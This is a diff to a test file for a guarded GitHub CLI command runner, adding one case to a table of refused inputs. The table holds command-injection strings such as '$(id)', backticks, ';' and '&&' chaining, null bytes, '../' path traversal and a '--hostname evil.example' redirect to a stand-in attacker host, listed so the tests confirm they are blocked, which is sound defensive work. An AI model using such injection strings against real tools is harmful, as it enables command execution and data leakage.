@@ -238,7 +238,7 @@ describe("a call that is refused", () => {
     "gh pr view 12; ls", "gh pr view 12 && ls", "gh pr view 12 | cat", "gh pr view 12 > x", "gh pr view $(id)",
     "gh pr view $HOME", "gh pr view ~", "gh pr view *", 'gh pr view "12"', "gh pr view 12\nls", "gh pr view 12\n",
     "gh pr view `id`", "gh pr view '`id`'", "gh pr view 1\0", "gh pr view '1\0'", "gh pr view '12",
-    "gh api graphql --hostname evil.example", "gh pr view 1 '--hostname=evil.example'",
+    "gh api graphql --hostname evil.example", "gh pr view 1 '--hostname=evil.example'", "gh pr comment 1 --body x --attach a.png",
     "GH_HOST=x gh pr view 12", "env gh pr view 12", "/usr/bin/gh pr view 12", "gh pr comment 1 --body-file ../x", "gh pr create --title x --body-file body.md",
   ])("starts nothing for %j, and does not repeat it", async (command) => {
     const { call, started, git } = await serve();
